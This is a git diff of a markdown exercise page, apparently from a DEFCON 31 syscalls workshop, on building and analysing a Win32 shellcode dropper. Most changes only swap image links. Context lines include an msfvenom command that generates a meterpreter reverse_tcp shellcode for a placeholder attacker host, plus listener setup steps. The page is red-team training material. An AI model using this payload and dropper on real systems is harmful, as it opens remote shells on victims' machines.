@@ -4,9 +4,6 @@ In this exercise we will create our first shellcode dropper based on **high leve
 
 ![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/c211aee2-a1ee-4928-a61c-c3df8835788b)
 
-<p align="center">
-  <img src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/14d3e025-71e5-4bba-bcdc-532c37f71a30.png" width="1000">
-</p>
 </details>
      
 ## Exercise tasks:
@@ -164,12 +161,12 @@ In this step, we will create our meterpreter shellcode for the Win32-Dropper poc
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Kali LPORT=80 -f c > /tmp/shellcode.txt
 ```
 <p align="center">
-<img width="696" alt="image" src="https://user-images.githubusercontent.com/50073731/235358025-7267f8c6-918e-44e9-b767-90dbd9afd8da.png">
+<img width="696" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1867f9bb-96d5-4335-b7de-8c4ebd97d7a2">
 </p>
     
 The shellcode can then be copied into the Win32-Dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
 <p align="center">
-<img width="479" alt="image" src="https://user-images.githubusercontent.com/50073731/235414557-d236582b-5bab-4754-bd12-5f7817660c3a.png">
+<img width="479" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/dc893b2f-b919-4a82-a2e7-3b0d5b4f9b1f">
 </p>
 </details>
     
@@ -193,7 +190,7 @@ set exitonsession false
 run
 ```
 <p align="center">
-<img width="510" alt="image" src="https://user-images.githubusercontent.com/50073731/235358630-09f70617-5f6e-4f17-b366-131f8efe19d7.png">
+<img width="510" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1df9fae7-a73c-4825-8c32-c52229d4758b">
 </p>
 </details>
  
@@ -202,10 +199,9 @@ Once the listener has been successfully started, you can run your compiled high_
 <details>
     
 <p align="center">
-<img width="674" alt="image" src="https://user-images.githubusercontent.com/50073731/235369228-84576762-b3b0-4cf7-a265-538995d42c40.png">
+<img width="674" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/5bbfc4a2-bbc5-4f8d-8350-51b9febc5c21">
 </p>
 </details>
-
 
 ## Dropper Analysis: dumpbin
 #### Task
@@ -223,7 +219,7 @@ dumpbin /imports Win32-API.exe
     <summary>Results</summary>   
 In the case of the Win32-Dropper, you should see that the Windows APIs VirtualAlloc, WriteProcessMemory, CreateThread and WaitForSingleObject are correctly imported into the Win32-Dropper from the kernel32.dll.
 <p align="center">
-<img width="693" alt="image" src="https://user-images.githubusercontent.com/50073731/235369396-dbad1178-e9a2-4c55-8c6a-fdc9362d864c.png">
+<img width="693" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/b14596b1-01b9-4c6d-9a13-7188aab8e42a">
 </p>
 </details>
 
@@ -235,10 +231,10 @@ Then we open x64dbg and attach to the running process, note that if you open the
      
 <details>
 <p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a8509e63-ddea-4dee-894f-b2266bb3e504.png">
+<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/d7b8f8ae-370c-4dde-8e7a-4631e0e926ea">
 </p>
 <p align="center">
-<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1d7959d0-9a35-451d-be18-826f4a832737.png">
+<img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/ae899e26-8595-4519-8532-bd7f688e2fbe">
 </p>            
 </details>    
 
@@ -251,6 +247,8 @@ Remember that no direct syscalls or similar are used in the Win32-Dropper. What 
      
 Checking the imported symbols in our Win32-Dropper, we should see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are imported from ``kernel32.dll``. So the result is the same as with dumpbin and seems to be valid.  
      
+![09](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/ac029189-6f5b-4f5d-b59e-0bb302220dd5)
+
 <p align="center">
 <img width="800" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/93836da7-aaf0-412d-8871-6cea88b00d83.png">   
 </p>  
